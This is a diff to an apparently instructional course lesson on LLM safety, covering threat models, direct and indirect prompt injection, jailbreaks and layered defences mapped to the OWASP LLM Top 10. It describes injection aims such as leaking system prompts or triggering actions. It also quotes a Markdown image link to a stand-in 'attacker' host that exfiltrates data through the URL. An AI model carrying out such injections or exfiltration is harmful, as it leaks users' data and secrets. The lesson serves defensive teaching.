@@ -17,7 +17,7 @@ verified: true
 ---
 # Safety: injection, jailbreaks and guardrails
 
-Week 9 introduced prompt injection; weeks 10's tools and memory raised the stakes. This lesson is the
+Week 9 introduced prompt injection; week 10's tools and memory raised the stakes. This lesson is the
 systematic version: what the attack surface is, what actually defends it, and how to test.
 
 ## Threat model first
@@ -31,8 +31,7 @@ Before defences, write down three things:
 - **What do they want?** Exfiltrate data (other users' records, your system prompt, secrets), cause an
   action (refund, deletion, email), or simply make the system say something that embarrasses you.
 
-Most real incidents come from the *third-party* row, which teams forget because they only test with
-themselves as the user.
+The *third party* is the attacker that teams forget, because they only test with themselves as the user.
 
 ## Injection vs jailbreak
 
@@ -55,23 +54,24 @@ The checklist's structure, which mirrors the OWASP LLM Top 10:
 
 **1. Structural controls (the ones that actually hold)**
 
-- **Instruction hierarchy**: system > user > tool output > retrieved content, enforced by how you build
-  the prompt (delimiters, week 9) and by what you allow each source to influence.
 - **Least privilege for tools**: read-only by default, scoped to the current user's data, allow-listed
   domains, tables and paths (week 10).
 - **Human approval for irreversible actions** — the OWASP "excessive agency" item.
 - **Sandboxing**: run tool execution in a container, never on the host.
 - **Rate limits and token caps**: unbounded consumption is a denial-of-wallet attack.
 
-**2. Filters (useful, porous)**
+**2. Prompting and filters (useful, porous)**
 
+- **Instruction hierarchy**: system > user > tool output > retrieved content. Providers train models to follow this
+  order, and delimiters (week 9) make it clearer. It lowers the odds of a successful injection; it doesn't enforce
+  anything.
 - Input scanning for known injection patterns (a classifier or a judge).
 - Output scanning for PII, secrets and policy violations before the response is returned.
-- Both catch the lazy attacks and miss the creative ones. Never make one a single point of failure.
+- All of these stop the lazy attacks and miss the creative ones. Never make one a single point of failure.
 
 **3. Output handling**
 
-The OWASP item people skip: **treat model output as untrusted input** to whatever consumes it. If your
+The OWASP item people skip ("improper output handling"): **treat model output as untrusted input** to whatever consumes it. If your
 UI renders Markdown, an injected `![](https://attacker/?data=…)` image exfiltrates whatever the model
 was tricked into putting in the URL. If your code executes the output, you have remote code execution.
 Escape, validate against a schema (week 9), and allow-list link and image destinations.
@@ -94,8 +94,8 @@ asks "what can a hostile one make it do?". Both belong in CI.
 
 - Write the threat model: attacker, surface, goal. The forgotten row is third-party content your system reads.
 - Direct injection (user), indirect injection (content the model reads), jailbreak (defeating the model's own policy) — different defences.
-- Prompting can't solve injection; structure can: instruction hierarchy, least privilege, human approval, sandboxing, rate limits.
-- Filters help and leak; never rely on one.
+- Prompting can't solve injection; structure limits the damage: least privilege, human approval, sandboxing, rate limits.
+- The instruction hierarchy and filters help and leak; never rely on one.
 - Treat model output as untrusted before rendering or executing it (Markdown images are an exfiltration path), and keep secrets out of the system prompt.
 - Red-team with a maintained attack suite, turn every successful attack into a regression case, and log everything.
 
